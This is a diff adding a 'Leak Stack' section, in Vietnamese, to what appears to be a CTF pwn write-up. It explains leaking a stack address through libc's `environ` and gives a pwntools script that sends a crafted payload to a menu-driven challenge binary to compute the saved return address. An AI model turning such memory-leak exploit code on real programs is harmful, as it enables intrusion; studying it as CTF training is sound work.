@@ -154,4 +154,35 @@ Truy cập chunk chứa `main_arena` và leak libc:
         libc_leak=u64(p.recv(6)+b'\x00\x00')
         libc.address=libc_leak-0x21ace0
 
+## Leak Stack
 
+Nằm trong phân vùng libc chứa 1 biến gọi là `environ`.
+
+<img width="940" height="192" alt="image" src="https://github.com/user-attachments/assets/cffa9e03-abec-403d-8748-de8a21d81287" />
+
+
+`environ` trỏ đến đầu danh sách các biến môi trường `envp` nằm ngay trong Stack. 
+
+Vì đã có libc base và tính được offset nên có thể leak địa chỉ ra như lúc leak Heap.
+
+- #STACK LEAK:
+
+        p.sendlineafter(b'choice:',b'2')
+        p.sendlineafter(b'username:',b'8')
+        p.sendlineafter(b'password:',b'1')
+        
+        payload=b'A'*8
+        payload+=p64(libc.sym['environ']-0x78)
+        p.sendlineafter(b'choice:',b'3')
+        p.sendlineafter(b'(MB) to use:',b'0')
+        p.sendlineafter(b'minutes to use:',b'0')
+        p.sendafter(b'(1-5):',payload)
+        
+        p.sendlineafter(b'choice:',b'2')
+        p.sendafter(b'username:',b'\x00')
+        p.sendafter(b'password:',b'\x00')
+        
+        p.sendlineafter(b'choice:',b'5')
+        p.recvuntil(b'Rating: ')
+        stack_leak=u64(p.recv(6)+b'\x00\x00')
+        saved_rip=stack_leak-0x120
